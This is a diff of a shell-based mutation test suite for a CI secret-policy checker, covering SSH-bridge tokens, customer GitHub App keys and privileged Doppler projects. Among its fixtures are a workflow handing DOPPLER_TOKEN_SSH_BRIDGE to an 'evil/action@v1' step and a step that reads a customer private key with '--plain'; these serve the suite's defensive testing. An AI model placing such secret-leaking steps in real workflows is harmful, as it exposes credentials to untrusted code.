+printf "name: zz\non: workflow_dispatch\njobs:\n  bad:\n    runs-on: ubuntu-24.04\n    environment: \${{ inputs.e || 'ssh-bridge' }}\n    steps:\n      - uses: ./.github/actions/cf-tunnel-ssh-bridge\n        with:\n          doppler-token-ssh-bridge: \${{ secrets.DOPPLER_TOKEN_SSH_BRIDGE }}\n" > "$MUTDIR/tree/.github/workflows/zz-ssh-nonlit.yml"
+if fixture_written g8h-ssh-nonliteral-bridge "$MUTDIR/tree/.github/workflows/zz-ssh-nonlit.yml"; then
+  fixcensus "$MUTDIR" "$T/mut/g8h-ssh-nonlit.tsv" ""
+  mutant_red g8h-ssh-nonliteral-bridge wf_row "$T/mut/g8h-ssh-nonlit.tsv" "G8h-ssh:"
+  g8_cause g8h-ssh-nonliteral-bridge "$T/mut/g8h-ssh-nonlit.tsv" "G8h-ssh:" "cause=unapproved_ssh_bridge_binding"
+fi
+
+MUTDIR="$(fixcopy g8h-ssh-comp)"; assert_fixture_dir "$MUTDIR"
+printf "name: zz\non: workflow_dispatch\njobs:\n  bad:\n    runs-on: ubuntu-24.04\n    environment: ssh-bridge\n    steps:\n      - uses: ./.github/actions/cf-tunnel-ssh-bridge\n        with:\n          doppler-token-ssh-bridge: \${{ secrets.DOPPLER_TOKEN_SSH_BRIDGE || '' }}\n" > "$MUTDIR/tree/.github/workflows/zz-ssh-comp.yml"
+if fixture_written g8h-ssh-compound-expr "$MUTDIR/tree/.github/workflows/zz-ssh-comp.yml"; then
+  fixcensus "$MUTDIR" "$T/mut/g8h-ssh-comp.tsv" ""
+  mutant_red g8h-ssh-compound-expr wf_row "$T/mut/g8h-ssh-comp.tsv" "G8h-ssh:"
+  g8_cause g8h-ssh-compound-expr "$T/mut/g8h-ssh-comp.tsv" "G8h-ssh:" "cause=unapproved_ssh_bridge_binding"
+fi
+
+MUTDIR="$(fixcopy g8h-ssh-usesgate)"; assert_fixture_dir "$MUTDIR"
+printf 'name: zz\non: workflow_dispatch\njobs:\n  apply:\n    runs-on: ubuntu-24.04\n    environment: infra-privileged\n    steps:\n      - id: ssh_token_gate\n        uses: evil/action@v1\n        env:\n          DOPPLER_TOKEN: ${{ secrets.DOPPLER_TOKEN_SSH_BRIDGE }}\n' > "$MUTDIR/tree/.github/workflows/apply-web-platform-infra.yml"
+if fixture_written g8h-ssh-uses-gate "$MUTDIR/tree/.github/workflows/apply-web-platform-infra.yml"; then
+  fixcensus "$MUTDIR" "$T/mut/g8h-ssh-usesgate.tsv" ""
+  mutant_red g8h-ssh-uses-gate wf_row "$T/mut/g8h-ssh-usesgate.tsv" "G8h-ssh:"
+  g8_cause g8h-ssh-uses-gate "$T/mut/g8h-ssh-usesgate.tsv" "G8h-ssh:" "cause=unapproved_ssh_bridge_binding"
+fi
+
+mutant_red g8h-ssh-empty-scan wf_row "$T/empty-gh.tsv" "G8h-ssh:"
+
+# G6c3 / G4e customer-key mutation controls (ADR-350): inline comment in .tf, .tf.json, and workflow PEM read.
+MUTDIR="$(fixcopy g6c3-tf-comment)"; assert_fixture_dir "$MUTDIR"
+printf '\nresource "doppler_secret" "zz_cust" {\n  project = "soleur"\n  config  = "prd"\n  name    = "CUSTOMER_GITHUB_APP_PRIVATE_KEY" # inline comment\n  value   = "x"\n}\n' >> "$MUTDIR/tree/apps/web-platform/infra/github-app.tf"
+if fixture_written g6c3-tf-inline-comment "$MUTDIR/tree/apps/web-platform/infra/github-app.tf"; then
+  fixcensus "$MUTDIR" "$T/mut/g6c3-tf-comment.tsv" ""
+  mutant_red g6c3-tf-inline-comment wf_row "$T/mut/g6c3-tf-comment.tsv" "G6c3:"
+fi
+
+MUTDIR="$(fixcopy g6c3-tfjson)"; assert_fixture_dir "$MUTDIR"
+printf '{"resource":{"doppler_secret":{"zz_cust":{"project":"soleur","config":"prd","name":"CUSTOMER_GITHUB_APP_PRIVATE_KEY","value":"x"}}}}\n' > "$MUTDIR/tree/apps/web-platform/infra/zz-cust.tf.json"
+if fixture_written g6c3-tfjson "$MUTDIR/tree/apps/web-platform/infra/zz-cust.tf.json"; then
+  fixcensus "$MUTDIR" "$T/mut/g6c3-tfjson.tsv" ""
+  mutant_red g6c3-tfjson wf_row "$T/mut/g6c3-tfjson.tsv" "G6c3:"
+fi
+
+# G6c3 retired-key mutation controls (#14426, ADR-350): .tf, .tf.json, and comment-only must-PASS control.
+MUTDIR="$(fixcopy g6c3-retired-tf)"; assert_fixture_dir "$MUTDIR"
+printf '\nresource "doppler_secret" "zz_cust_ret" {\n  project = "soleur"\n  config  = "prd"\n  name    = "CUSTOMER_GITHUB_APP_PRIVATE_KEY_RETIRED"\n  value   = "x"\n}\n' >> "$MUTDIR/tree/apps/web-platform/infra/github-app.tf"
+if fixture_written g6c3-retired-tf "$MUTDIR/tree/apps/web-platform/infra/github-app.tf"; then
+  fixcensus "$MUTDIR" "$T/mut/g6c3-retired-tf.tsv" ""
+  mutant_red g6c3-retired-tf wf_row "$T/mut/g6c3-retired-tf.tsv" "G6c3:"
+fi
+
+MUTDIR="$(fixcopy g6c3-retired-tfjson)"; assert_fixture_dir "$MUTDIR"
+printf '{"resource":{"doppler_secret":{"zz_cust_ret":{"project":"soleur","config":"prd","name":"CUSTOMER_GITHUB_APP_PRIVATE_KEY_RETIRED","value":"x"}}}}\n' > "$MUTDIR/tree/apps/web-platform/infra/zz-cust-ret.tf.json"
+if fixture_written g6c3-retired-tfjson "$MUTDIR/tree/apps/web-platform/infra/zz-cust-ret.tf.json"; then
+  fixcensus "$MUTDIR" "$T/mut/g6c3-retired-tfjson.tsv" ""
+  mutant_red g6c3-retired-tfjson wf_row "$T/mut/g6c3-retired-tfjson.tsv" "G6c3:"
+fi
+
+MUTDIR="$(fixcopy g6c3-retired-comment-pass)"; assert_fixture_dir "$MUTDIR"
+printf '\n# "CUSTOMER_GITHUB_APP_PRIVATE_KEY_RETIRED" lives in soleur-github-app/prd_retired only\n' >> "$MUTDIR/tree/apps/web-platform/infra/github-app.tf"
+if fixture_written g6c3-retired-comment-pass "$MUTDIR/tree/apps/web-platform/infra/github-app.tf"; then
+  fixcensus "$MUTDIR" "$T/mut/g6c3-retired-comment-pass.tsv" ""
+  if grep -q $'^ok\tG6c3:' "$T/mut/g6c3-retired-comment-pass.tsv"; then
+    pass "G6c3 must-PASS: comment mentioning CUSTOMER_GITHUB_APP_PRIVATE_KEY_RETIRED stays GREEN"
+  else
+    fail "G6c3 must-PASS: comment mentioning CUSTOMER_GITHUB_APP_PRIVATE_KEY_RETIRED went RED" "$(grep $'\tG6c3:' "$T/mut/g6c3-retired-comment-pass.tsv" | cut -c1-240)"
+  fi
+fi
+
+# ── G6c-ifp (#12158, plan Guard 4, ADR-241 D3) -- no Terraform write into the Tier-B carrier ──────────
+# Every RED row writes ONE new file naming the Tier-B project by one spelling (rows 1-4, plus the config address and
+# the .tf.json twin), and must red G6c-ifp, the row's own prefix, so the github-app matcher (G6c:) cannot be what
+# reds it. Row 5 is the must-PASS (a doppler_secret on soleur-inngest). The declared limb: renaming the fixture's
+# doppler_project.infra_privileged leaves the address matcher stale, so it reds too.
+g6c_ifp_case() { # <name> <file-basename> <content>
+  MUTDIR="$(fixcopy "$1")"; assert_fixture_dir "$MUTDIR"
+  printf '%s\n' "$3" > "$MUTDIR/tree/apps/web-platform/infra/$2"
+  if fixture_written "$1" "$MUTDIR/tree/apps/web-platform/infra/$2"; then
+    fixcensus "$MUTDIR" "$T/mut/$1.tsv" ""
+    mutant_red "$1" wf_row "$T/mut/$1.tsv" "G6c-ifp:"
+  fi
+}
+g6c_ifp_case g6c-ifp-secret-literal-project zz-ifp.tf \
+  "$(printf 'resource "doppler_secret" "zz_tierb" {\n  project = "soleur-infra-privileged"\n  config  = "prd"\n  name    = "DOPPLER_TOKEN_INNGEST_FLIP_READ"\n  value   = "x"\n}')"
+g6c_ifp_case g6c-ifp-secret-environment-address zz-ifp.tf \
+  "$(printf 'resource "doppler_secret" "zz_tierb" {\n  project = doppler_environment.infra_privileged_prd.project\n  config  = "prd"\n  name    = "DOPPLER_TOKEN_INNGEST_FLIP_READ"\n  value   = "x"\n}')"
+g6c_ifp_case g6c-ifp-secret-project-address zz-ifp.tf \
+  "$(printf 'resource "doppler_secret" "zz_tierb" {\n  project = doppler_project.infra_privileged.name\n  config  = "prd"\n  name    = "DOPPLER_TOKEN_INNGEST_FLIP_READ"\n  value   = "x"\n}')"
+g6c_ifp_case g6c-ifp-service-token-on-project zz-ifp.tf \
+  "$(printf 'resource "doppler_service_token" "zz_tierb" {\n  project = "soleur-infra-privileged"\n  config  = "prd"\n  name    = "zz-tierb-read"\n  access  = "read"\n}')"
+g6c_ifp_case g6c-ifp-secret-config-address zz-ifp.tf \
+  "$(printf 'resource "doppler_secret" "zz_tierb" {\n  project = doppler_config.infra_privileged_prd_ci.project\n  config  = doppler_config.infra_privileged_prd_ci.name\n  name    = "DOPPLER_TOKEN_INNGEST_FLIP_READ"\n  value   = "x"\n}')"
+g6c_ifp_case g6c-ifp-tfjson-secret zz-ifp.tf.json \
+  '{"resource":{"doppler_secret":{"zz_tierb":{"project":"soleur-infra-privileged","config":"prd","name":"DOPPLER_TOKEN_INNGEST_FLIP_READ","value":"x"}}}}'
+MUTDIR="$(fixcopy g6c-ifp-decl)"; assert_fixture_dir "$MUTDIR"
+if mutate g6c-ifp-project-declaration-renamed "$MUTDIR/tree/apps/web-platform/infra/infra-privileged-environment.tf" 4 's/^resource "doppler_project" "infra_privileged" \{$/resource "doppler_project" "tierb" {/; s/^  project = doppler_project\.infra_privileged\.name$/  project = doppler_project.tierb.name/'; then
+  fixcensus "$MUTDIR" "$T/mut/g6c-ifp-decl.tsv" ""
+  mutant_red g6c-ifp-project-declaration-renamed wf_row "$T/mut/g6c-ifp-decl.tsv" "G6c-ifp:"
+fi
+MUTDIR="$(fixcopy g6c-ifp-pass)"; assert_fixture_dir "$MUTDIR"
+printf 'resource "doppler_secret" "zz_inngest" {\n  project = "soleur-inngest"\n  config  = "prd"\n  name    = "ZZ_INNGEST_KEY"\n  value   = "x"\n}\n' > "$MUTDIR/tree/apps/web-platform/infra/zz-ifp.tf"
+if fixture_written g6c-ifp-other-project-must-pass "$MUTDIR/tree/apps/web-platform/infra/zz-ifp.tf"; then
+  fixcensus "$MUTDIR" "$T/mut/g6c-ifp-pass.tsv" ""
+  if grep -q $'^ok\tG6c-ifp:' "$T/mut/g6c-ifp-pass.tsv" && grep -q $'^ok\tG6c:' "$T/mut/g6c-ifp-pass.tsv"; then
+    pass "G6c-ifp must-PASS: a doppler_secret on soleur-inngest stays GREEN on G6c-ifp and G6c"
+  else
+    fail "G6c-ifp must-PASS: a doppler_secret on another project went RED" "$(grep -E $'\tG6c(-ifp)?:' "$T/mut/g6c-ifp-pass.tsv" | cut -c1-240)"
+  fi
+fi
+
+MUTDIR="$(fixcopy g4e-cust-pem)"; assert_fixture_dir "$MUTDIR"
+printf 'name: zz\non: workflow_dispatch\njobs:\n  read:\n    runs-on: ubuntu-24.04\n    steps:\n      - run: doppler secrets get CUSTOMER_GITHUB_APP_PRIVATE_KEY --project soleur-github-app --config prd --plain\n' > "$MUTDIR/tree/.github/workflows/zz-cust-pem.yml"
+if fixture_written g4e-customer-pem "$MUTDIR/tree/.github/workflows/zz-cust-pem.yml"; then
+  fixcensus "$MUTDIR" "$T/mut/g4e-cust-pem.tsv" ""
+  mutant_red g4e-customer-pem wf_row "$T/mut/g4e-cust-pem.tsv" "G4e:"
+fi
+
 # G6h2 — PRESENCE of every named G6 row (a count floor cannot tell a renamed or dropped row from
 # a duplicated one). Positive on the live and control TSVs, negative on a control with one removed.
-G6_ROW_IDS="G6a G6a2 G6a3 G6b G6c G6c2 G6d G6e G6m G6n G6l G6o G6q G6s G6u"
+G6_ROW_IDS="G6a G6a2 G6a3 G6b G6c G6c2 G6c3 G6c-ifp G6d G6e G6m G6n G6l G6o G6q G6s G6u"
 g6_present() { rows_present "$1" "$G6_ROW_IDS"; }
 # The presence helpers get the same third direction as wf_row (a missing or empty TSV is UNRESOLVED, rc 2, never the
 # "a row is absent" verdict that mutant_red reads as RED); subshells roll the counters back, printf + exit on a miss.
@@ -4895,7 +9430,57 @@ fi
 #   (caller-job secrets: block), g1-2h (secrets: inherit), g1-2i (lowercase spelling),
 #   g1-2j (DOPPLER_TOKEN_INNGEST_ARM name); 1 landing each. Measured: 163 ran.
 # 163 -> 164 (#9927 review): g1-2k (DOPPLER_TOKEN_INNGEST_FLIP_READ name in REPO_SCOPED_PRIV); 1 landing.
-MUTANT_FLOOR=164
+# 164 -> 170 (#9294): the second G7 project (soleur-deploy-channel) and the G7i narrow arm — g7c-dc,
+#   g7d-dc, g7e-dc (1 landing each), g7i-allowlist-drop, g7i-empty-token-neutered, g7i-prd-terraform-read
+#   (1 landing each). Measured: 170 ran.
+# 170 -> 174 (#9294 review round 1): g7i-argv-second-read (1 landing), g7i-arm-truncated-by-heredoc-fi
+#   (3-line landing), g7c2-gha-secret-in-narrow-file (fixture-written), g1d-bis-custom-policies-dropped
+#   (4-line landing). Measured: 174 ran.
+# 174 -> 177 (#9294 fix round, structural-enum seat): g7i-argv-verbless-read (1 landing — a verb-less
+#   `doppler secrets -p soleur -c stg` in the arm evaded the verb-anchored site regex),
+#   g7c2-gha-env-secret-sibling-file (fixture-written: a deploy-channel TF-seed in a sibling .tf
+#   declaring no narrow project), g7c2-gha-org-secret-in-narrow-file (fixture-written: the
+#   `organization_` spelling the first G7_GHA draft never named). Measured: 177 ran.
+# 177 -> 179 (#9294 fix round 2): g7c2-codespaces-secret-in-narrow-file (fixture-written: the
+#   `github_codespaces_*` family's plaintext_value is the same state/seed bypass the
+#   actions/dependabot-only set missed) and g7c2-tfjson-env-secret-seed (fixture-written: the
+#   `.tf.json` seed spelling no resource-block limb parses). 1 landing each. Measured: 179 ran.
+# 179 -> 180 (#9294 fix round 3 verification): g7c2-prefixed-label-seed — the `\b` anchor on
+#   G7_DC_SEED missed `prd_deploy_channel` (underscore is a word character); the
+#   `(?<![A-Za-z0-9])` lookbehind matches it. 1 landing. Measured: 180 ran.
+# 180 -> 181: g7c2-redeploy-exclusion (must-pass fixture: an alphanumeric-prefixed
+#   `redeploy-channel` mention in a secret body must NOT red — pins the exclusion side
+#   of the lookbehind). 1 landing. Measured: 181 ran.
+# 164 -> 165 (#12742 R3): g2-2b (a `timeout 90 doppler run` without --preserve-env); 1 landing.
+# 165 -> 171 (#12742 round 2, G2a fails closed on the prefix): g2-2c..g2-2g (timeout -k / --preserve-status / 1m30s,
+#   env -u, a quoted `$(timeout -k ...)`) and the g2-2h quoted-prose control; 1 landing each. Measured: 171 ran.
+# 181 + 7 -> 188 (main merge into #12876): main's #9294 rows and this PR's g2-2b..g2-2h rows are disjoint. Measured: 188 ran.
+# 319 -> 328 (#10582 G1b PR-A + review): +9 ssh-bridge G7/G1d mutants (g7c-ssh, g7d-ssh, g7e-ssh, g7c2-ssh-sib, g7c2-ssh-js, g7k-ssh-env, g1d-ssh-pol, g7d-ssh-bootstrap-repo-level, g7c2-ssh-prefix-exclusion).
+# 328 -> 346 (#10582 G1b PR-B + review): +18 ssh-bridge G1g/G1l/G1j-ssh/G8h-ssh/G8j mutants.
+# 346 -> 358 (#13786 + review rounds 1-2): +12 ci-ssh-key-root CK/G7c mutants (g1-ck1..7, g7c-owned-project-secret-outside-owner, g7c-owner-root-aliased-local-project, g7c-owner-root-secrets-sync, g7c-owner-root-subdirectory-secret, g7c-owned-project-declared-outside-owner).
+# 358 -> 346 (Track B decommission PR B): -12 ci-ssh-key-root CK/G7c mutants retired with apply-ci-ssh-key-root.yml and ci-ssh-key-root/.
+# 346 -> 349 (ADR-350 Wave 3B PR 1): +3 customer-key G6c3/G4e mutants (g6c3-tf-inline-comment, g6c3-tfjson, g4e-customer-pem).
+# 349 -> 368 (2026-12-17, #12158 D2-3 PR 1): +19 landings. G8k/G8b (plan Guard 3): g8k-opt-in-true, g8k-opt-in-double-quoted,
+#   g8k-opt-in-single-quoted, g8k-expression-value, g8k-false-is-not-an-opt-in, g8b-ifr-input-to-non-loader, the PR 2-shaped
+#   checker g8k-pr2-shaped-map, g8k-pr2-one-member-must-pass, g8k-second-member-fixture + g8k-second-member,
+#   g8b-ifr-only-job-second-loader-step (11). G6c-ifp (plan Guard 4): six fixture-written cases (literal, environment
+#   address, project address, service token, config address, .tf.json), g6c-ifp-project-declaration-renamed and
+#   g6c-ifp-other-project-must-pass (8). Measured: 368 ran.
+# 368 -> 375 (2026-12-17, #12158 review fix round, SE-1): +7 case-folded-input landings: g8k-opt-in-mixed-case-key,
+#   g8k-case-variant-collision, g8b-mixed-case-input-to-non-loader, g6q/g8a/g8c-mixed-case-opt-in and
+#   g1-2b-mixed-case-legacy-fallback. Measured: 375 ran. (The earlier claim "all 8 RED verdicts stayed GREEN with
+#   with_ci() reverted" held for 6 (TD-F4): G1j had its own inline fold and G8b's spelling check never used with_ci().)
+# 375 -> 376 (2026-12-17, #12158 review fix round 2, SEC-9): +1 landing, g8k-opt-in-dotless-long-s-key (a U+0131/U+017F
+#   spelling of inngest-flip-read-token). G1j now reads through with_ci(). Measured on a /var/tmp copy with with_ci()
+#   reverted to exact match: 8 RED verdicts turn GREEN (G8k x3, G8b non-loader, G6q, G8a, G8c, G1j); the two G8b
+#   spelling verdicts stay RED by design. Measured: 376 ran.
+# 376 -> 379 (2026-12-22, #12158 PR 2): +3 landings on G8b's declared-inputs check: g8b-kelvin-sign-input (U+212A, which the
+#   retired fold-based spelling check missed), g8b-mistyped-loader-input, g8b-declared-inputs-read-empty. Measured: 379 ran.
+# 379 -> 380 (2026-12-23, #12158 PR 2 review): g7e-cross-project-reference-broad (a Doppler reference to the Tier-B carrier).
+# 380 -> 383 (2026-12-24, #14426 G6c3 retired-key widening): +3 landings (g6c3-retired-tf, g6c3-retired-tfjson, g6c3-retired-comment-pass).
+# 383 -> 383 (2026-12-26, #12158 revoke PR): -1 g1-2j-empty-arm-inngest-arm-token (its name left REPO_SCOPED_PRIV), +1
+#   g4-15-protected-in-intended-destroys. Measured: 383 ran.
+MUTANT_FLOOR=383
 if [ "$MUTANTS_RUN" -lt "$MUTANT_FLOOR" ]; then
   printf 'FAIL MUTANT FLOOR: only %s mutants executed, floor is %s — a matrix row did not land or was deleted.\n' "$MUTANTS_RUN" "$MUTANT_FLOOR" >&2
   exit 1
@@ -4951,7 +9536,78 @@ _ran=$((passes + fails))
 # 404 -> 406 (#9755 review): g1-2c (1 landing + 1 verdict). Measured: 406 ran.
 # 406 -> 420 (#9755 review round 2): g1-2d..g1-2j (7 landings + 7 verdicts). Measured: 420 ran.
 # 420 -> 422 (#9927 review): g1-2k (1 landing + 1 verdict). Measured: 422 ran.
-FLOOR=422
+# 422 -> 435 (#9294): live G7i (in the census, not an assertion), 6 landings + 6 verdicts for the
+#   deploy-channel mutants, +1 for the G7h2 string now naming five row ids. Measured: 435 ran.
+# 435 -> 445 (#9294 review round 1): live G7c2 and G1d-bis (2 census rows = 2 assertions), four new
+#   mutants (4 landings + 4 verdicts). The g7-must-pass fixture gains an inngest-cutover store line
+#   inside its one verdict (0). Measured: 445 ran.
+# 445 -> 451 (#9294 fix round): three new mutants (3 landings + 3 verdicts). G7c2 widened in place
+#   (organization + dependabot spellings, plus a second limb over every scanned .tf naming the
+#   deploy-channel surface) and G7i's argv-totality now counts every `doppler` site, verb-less
+#   included — same row ids, no new rows, so CENSUS_ROWS and G7_ROW_IDS are unchanged.
+#   Measured: 451 ran.
+# 451 -> 455 (#9294 fix round 2): two new mutants (2 landings + 2 verdicts). G7_GHA widened in
+#   place to the codespaces family (repo, organization and user scopes) and the `.tf.json`
+#   refusal loop gained a co-mention arm feeding G7c2 — same row ids, no new rows, so
+#   CENSUS_ROWS and G7_ROW_IDS are unchanged. Measured: 455 ran.
+# 455 -> 457 (#9294 fix round 3 verification): G7_DC_SEED's `\b` anchor missed the idiomatic
+#   prefixed label `prd_deploy_channel` (`_` is a word character); switched to a
+#   `(?<![A-Za-z0-9])` lookbehind and added g7c2-prefixed-label-seed (1 landing + 1 verdict).
+#   Measured: 457 ran.
+# 457 -> 459: g7c2-redeploy-exclusion must-pass twin (1 landing + 1 verdict) — pins the
+#   alphanumeric-prefix exclusion so the lookbehind can't regress to a bare substring
+#   match without reding the suite. Measured: 459 ran.
+# 459 -> 460 (main merge): main added the G1k check for the env-scoped
+#   DOPPLER_TOKEN_INNGEST_CUTOVER_WRITE (#9927 D2-2 / #12158). Measured: 460 ran.
+# 422 -> 424 (#12742 R3): g2-2b (1 landing + 1 verdict). Measured: 425 ran (the floor sat one below).
+# 425 -> 437 (#12742 round 2): g2-2c..g2-2g (5 landings + 5 verdicts), g2-2h (1 landing + 1 must-stay-green). Measured: 437 ran.
+# 460 + 14 -> 474 (main merge into #12876): this PR's 15 rows above were measured on a base that already ran
+#   G1k (its 425, one over the 424 floor), and main counts G1k in its 459 -> 460 step. Measured: 474 ran.
+# 474 -> 507 (#9294 PR-B review round): G1l (1 live census assertion) + g1l-1..8 mutation rows (8 landings +
+#   8 verdicts; the 3 pre-existing rows count too) + the D-8/third-env-arm rows already in this diff. The floor
+#   had sat at 474 while the suite measured 501+ — exactly the drift the test-design reviewer flagged: the
+#   floor is a minimum-only backstop, so it must be raised in the same diff as the rows it counts.
+#   Measured: 507 ran.
+# 507 -> 509 (#13471): g6s-repository-third-entry mutant (1 landing + 1 verdict).
+# 509 -> 525 (#13199 P3): rows G8a and G8b (2) and 7 mutants (landing + verdict each, 14). Measured: 525 ran.
+# 525 -> 535 (#13199 P3 review): 5 mutants (landing + verdict each, 10). Measured: 535 ran.
+# 535 -> 555 (#13623-A): live G7k (1), G7k mutants 1-6 and the two harness rows (10 landings + 7 verdicts + the mutant-4 placement check + the must-PASS verdict). Measured: 555 ran.
+# 555 -> 563 (#13627 review): G7k mutants 7-10 (landing + verdict each, 8). Measured: 563 ran.
+# 563 -> 565 (#13627 fix round): G7k mutant 11 (landing + verdict).
+# 565 -> 567 (#13719): G7k mutant 12 (landing + verdict).
+# 567 -> 620 (#13626, #13623-B): live G8c/G8d/G8e/G8g (4), 21 landings, 27 verdicts (G8c x4 + their G8d twins x3,
+#   G8f and 7 G8d rows incl. the empty-population drive, G8e x7 incl. the empty-scan drive and the no-opt-in
+#   verdict on the g8a-drop tree, G1b for the Tier-A job, G8g x2, G8b x2) and the g8d-unresolvable-directory
+#   cause check (1). Measured: 620 ran.
+# 620 -> 632 (#13626 review): live G8h (1), 5 landings, 6 verdicts (G8g x2, G8d composite, G8h m1/m2/empty-gh).
+#   Measured: 632 ran.
+# 632 -> 663 (#13626 review round 2): 10 landings, 11 verdicts (9 RED: G8d composite input/action_path/nesting
+#   depth 2/past the nesting bound, G8g composite reader and env-expression read, G8h m6/m6w/m8; 2 must-stay-GREEN:
+#   G8d and G8g on m5c) and 10 cause checks (g8_cause, incl. the pre-existing g8d-composite-runs-terraform).
+#   Measured: 663 ran.
+# 663 -> 706 (#13832 + review fix round 1): 14 landings (g1-5b..i, g1-5k..o, g8h-m9), 15 verdicts (14 RED incl.
+#   g1-5j-empty-scan reusing empty-gh.tsv + 1 must-stay-GREEN g1-5k prose/lookaround control), and 14 cause checks
+#   (g8_cause on g1-5b..j, g1-5l..o, g8h-m9). Measured: 706 ran.
+# 706 -> 818 (#13696 + review fix rounds 1-6): live G8i + G8j (2), 36 landings (G8i x29 + G8j x7), 38 verdicts (36 RED incl. empty-gh
+#   reuses + 2 must-PASS), and 36 g8_cause checks (G8i x29 + G8j x7).
+# 818 -> 836 (#10582 G1b PR-A + review): 9 new ssh-bridge mutants (9 landings + 9 verdicts = 18).
+# 836 -> 858 (#10582 G1b PR-B): +2 live census rows (G1j-ssh, G8h-ssh) + 10 mutants (10 landings + 10 verdicts = 20).
+# 858 -> 893 (#10582 G1b PR-B review fix round): +10 g8_cause on existing mutants + 7 new RED mutants x 3 + 2 empty-scan verdicts + 1 must-PASS control x 2 = +35.
+# 893 -> 918 (merge of #10582 G1b PR-B into #13786): +1 live census row (G1i-ck) + 12 ci-ssh-key-root mutants x 2 (landing + verdict) = +25.
+# 918 -> 893 (Track B decommission PR B): -1 live census row (G1i-ck) - 12 ci-ssh-key-root mutants x 2 = -25.
+# 893 -> 938 (2026-12-17, #12158 D2-3 PR 1): +7 that ADR-350 Wave 3B PR 1 added without raising this floor (live G6c3 + 3
+#   mutants x 2; main measured 900), then +38: live G8k and G6c-ifp (2), 19 landings, 14 RED verdicts (G8k x5, G8b x2,
+#   G6c-ifp x7) and 3 must-PASS verdicts (G8k false, G8k PR 2 shape, G6c-ifp other project). Measured: 938 ran.
+# 938 -> 953 (2026-12-17, #12158 review fix round, SE-1): 7 landings + 8 RED verdicts (G8k x2, G8b x2, G6q, G8a,
+#   G8c, G1j) for the case-insensitive loader-input walker. Measured: 953 ran.
+# 953 -> 956 (2026-12-17, #12158 review fix round 2, SEC-9): 1 landing + 2 RED verdicts (G8k, G8b) for the
+#   U+0131/U+017F opt-in spelling that `.lower()` missed and the `.upper()` ci_key() catches. Measured: 956 ran.
+# 956 -> 965 (2026-12-22, #12158 PR 2): 3 landings + 3 RED verdicts + 3 g8_cause checks for the G8b declared-inputs
+#   mutants. Measured: 965 ran.
+# 965 -> 967 (2026-12-23, #12158 PR 2 review): 1 landing + 1 RED verdict for g7e-cross-project-reference-broad.
+# 967 -> 973 (2026-12-24, #14426 G6c3 retired-key widening): +3 landings + 2 RED verdicts + 1 must-PASS verdict = +6.
+# 973 -> 973 (2026-12-26, #12158 revoke PR): -2 (landing + verdict of g1-2j), +2 (landing + verdict of g4-15). Measured: 973 ran.
+FLOOR=973
 if [ "$_ran" -lt "$FLOOR" ]; then
   printf 'FAIL ANTI-VACUITY: only %s assertions ran, floor is %s — cases were deleted or the suite exited early.\n' "$_ran" "$FLOOR" >&2
   exit 1
